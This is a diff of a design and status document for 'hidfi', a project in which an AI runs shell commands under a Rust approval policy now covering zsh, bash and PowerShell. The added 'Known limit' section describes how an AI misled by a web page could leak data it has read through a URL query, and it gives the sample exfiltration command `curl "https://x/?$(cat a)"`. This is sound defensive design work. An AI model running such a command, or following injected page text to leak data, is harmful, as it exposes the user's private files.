@@ -3,8 +3,8 @@
 Status: **being built** (2026-12-23), not released. Done on macOS and Linux: the policy (`hidfi-core/src/policy.rs`), the
 live session (`hidfi-stream/src/task.rs`), the conversation in the AI tab, remembered tasks (`hidfi-stream/src/recipe.rs`),
 the notices. "Play NBX", said or typed, runs the
-remembered task with its blank filled (D-41). Not done: PowerShell rules (on Windows every command is put to the person),
-waking the computer first.
+remembered task with its blank filled (D-41). PowerShell has its own rules (D-42).
+Not done: a whole conversation with the real Claude on Windows (the VM has no Claude signed in), waking the computer first.
 
 ## What was wrong with Ask (D-27, D-28)
 
@@ -73,10 +73,18 @@ Limits: one task learned so far, macOS only, small numbers, and opening on the s
 
 ## Order of work
 
-1. (done: macOS, Linux) The policy in Rust. Next: PowerShell rules of its own, measured in the Windows VM.
+1. (done) The policy in Rust: zsh/bash, and Windows PowerShell 5.1 (`policy/powershell.rs`), compared with Windows' own parser.
 2. (done) The live session in the Companion; steps, questions and answers on the dashboard; Stop at any moment.
 3. (done) The dashboard: a conversation - what it is doing, one yes for the task, a question card to tap, type or speak into.
 4. (done: save, name, change, run, forget from the dashboard) Remembered tasks. (done) "play NBX" picks the task and fills
    its blank: at once when said or typed, one tap when it comes from the phone's Shortcut (D-41). Next: Wake-on-LAN first.
-5. The same on Windows, measured in the VM.
+5. The same on Windows, measured in the VM. (done: the rules, remembered tasks without AI. Next: the conversation with Claude
+   signed in; one PowerShell for a step and its check - each start costs seconds in the VM.)
 6. (done) Notices redesigned.
+
+## Known limit
+
+The rules judge what a command does, not what an address carries. An AI misled by a page could put something it has read
+into a web address (`https://.../?q=...`): that is "look" or "show". A command's own output put straight into an address
+is asked about (`curl "https://x/?$(cat a)"`); text the AI already knows cannot be told from a search. Deleting, sending
+with POST, and changes after reading the web still ask.
